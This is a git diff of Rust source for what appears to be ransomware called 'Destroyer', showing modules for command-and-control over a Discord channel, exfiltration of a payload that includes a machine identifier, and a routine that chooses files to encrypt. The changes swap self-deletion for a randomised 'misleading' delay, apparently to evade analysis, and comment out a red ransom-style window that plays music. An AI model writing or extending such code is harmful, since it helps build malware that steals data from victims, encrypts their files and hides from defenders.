@@ -4,13 +4,14 @@ mod c2;
 mod pkg;
 
 use crate::c2::c2_manager::{C2, ExfilPayload};
-use crate::c2::discord::{DiscordWebhook , DiscordChannel};
+use crate::c2::discord::DiscordChannel;
 use crate::c2::fallback::Fallback;
 
 use std::path::{Path, PathBuf};
 use std::time::Duration;
 use zeroize::Zeroize;
 use eframe::egui::Color32;
+use rand::RngExt;
 
 mod gui;
 // use fluxencrypt::{env, keys::private_key};
@@ -83,21 +84,15 @@ impl Destroyer {
 
     fn run(&self) {
         if Destroyer::already_effected() {
-            Destroyer::self_removing();
+            pkg::behavior_misleading(rand::rng().random_range(500..1000));
+            std::process::exit(0);
         }
 
 
         self.send_to_c2();
-        gui::window::GUI_window::new(self.exfil_payload.machine_identifier.clone(),Color32::from_rgb(255, 0, 0))
-            .play_music()
-            .build_gui();
-    }
-
-    fn self_removing() {
-        match self_replace::self_delete()  {
-            Ok(()) => std::process::exit(0),
-            Err(_) => std::process::exit(0)
-        };
+        // gui::window::GUI_window::new(self.exfil_payload.machine_identifier.clone(),Color32::from_rgb(255, 0, 0))
+        //     .play_music()
+        //     .build_gui();
     }
 
     fn should_encrypt(&self, path: &Path,) -> bool {
@@ -132,7 +127,6 @@ impl Destroyer {
         c2.destroy();
         payload.destroy();
         url.zeroize();
-
     }
 
 }
